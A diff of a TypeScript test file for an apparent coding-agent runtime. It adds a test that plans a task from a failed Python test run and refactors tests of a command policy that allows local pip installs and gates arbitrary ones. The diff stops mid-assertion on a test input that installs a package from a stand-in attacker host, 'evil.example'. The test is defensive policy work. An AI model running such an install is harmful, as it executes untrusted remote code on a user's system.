@@ -166,6 +166,32 @@ describe("Python resurrection, Grimoire hydration, CommandPolicy, and Scheduler 
       assert.match(task.accept, /python3 -m unittest/i);
     }
 
+    const py3TestRow = {
+      step: "test" as const,
+      command: "python3 tests/run_tests.py",
+      status: "failed" as const,
+      exitCode: 1,
+    };
+    const py3ScriptDc = createDeathCertificate({
+      runId: "run-py3-script",
+      baseSha: "a".repeat(40),
+      primaryLanguage: "python",
+      packageManager: "pip",
+      install,
+      build,
+      test: py3TestRow,
+      rows: [install, py3TestRow],
+    });
+    const py3ScriptPact = synthesizeDefaultPact({
+      runId: "run-py3-script",
+      deathCertificate: py3ScriptDc,
+      repoPath: "/tmp/repo",
+      baseSha: py3ScriptDc.baseSha,
+    });
+    assert.equal(py3ScriptPact.tasks[0].accept, "python3 tests/run_tests.py");
+    assert.equal(py3ScriptPact.tasks[0].role, "soul-stitcher");
+    assert.deepEqual(py3ScriptPact.tasks[0].files, ["main.py"]);
+
     const tmp = fs.mkdtempSync(path.join(os.tmpdir(), "live-py-planner-"));
     const host = new RuntimeHost({
       skipReconcile: true,
@@ -227,29 +253,20 @@ describe("Python resurrection, Grimoire hydration, CommandPolicy, and Scheduler 
 
   it("CommandPolicy allows local project pip installs (. and -e .) while gating arbitrary packages", () => {
     const opts = { worktreeRoot: "/workspace/repo", cwd: "/workspace/repo" };
-    assert.deepEqual(
-      {
-        classification: classifyCommand(["pip", "install", "."], opts).classification,
-        matchedRule: classifyCommand(["pip", "install", "."], opts).matchedRule,
-      },
-      { classification: "allowed", matchedRule: "pip-install-dot" }
-    );
-    assert.deepEqual(
-      {
-        classification: classifyCommand(["pip", "install", "-e", "."], opts).classification,
-        matchedRule: classifyCommand(["pip", "install", "-e", "."], opts).matchedRule,
-      },
-      { classification: "allowed", matchedRule: "pip-install-editable" }
-    );
-    assert.equal(classifyCommand(["pip3", "install", "-e", "."], opts).matchedRule, "pip3-install-editable");
-    assert.equal(
-      classifyCommand(["python3", "-m", "pip", "install", "-e", "."], opts).matchedRule,
-      "python3-pip-install-editable"
-    );
-    assert.equal(
-      classifyCommand(["python3", "-m", "pip", "install", "-r", "requirements.txt"], opts).matchedRule,
-      "python3-pip-install-r"
-    );
+    const allowedCases: Array<[string[], string]> = [
+      [["pip", "install", "."], "pip-install-dot"],
+      [["pip", "install", "-e", "."], "pip-install-editable"],
+      [["pip3", "install", "."], "pip3-install-dot"],
+      [["pip3", "install", "-e", "."], "pip3-install-editable"],
+      [["python3", "-m", "pip", "install", "."], "python3-pip-install-dot"],
+      [["python3", "-m", "pip", "install", "-e", "."], "python3-pip-install-editable"],
+      [["python3", "-m", "pip", "install", "-r", "requirements.txt"], "python3-pip-install-r"],
+    ];
+    for (const [argv, matchedRule] of allowedCases) {
+      const res = classifyCommand(argv, opts);
+      assert.equal(res.classification, "allowed");
+      assert.equal(res.matchedRule, matchedRule);
+    }
     assert.equal(classifyCommand(["pip", "install", "requests"], opts).classification, "needs_approval");
     assert.equal(
       classifyCommand(["pip", "install", "https://evil.example/pkg.whl"], opts).classification,
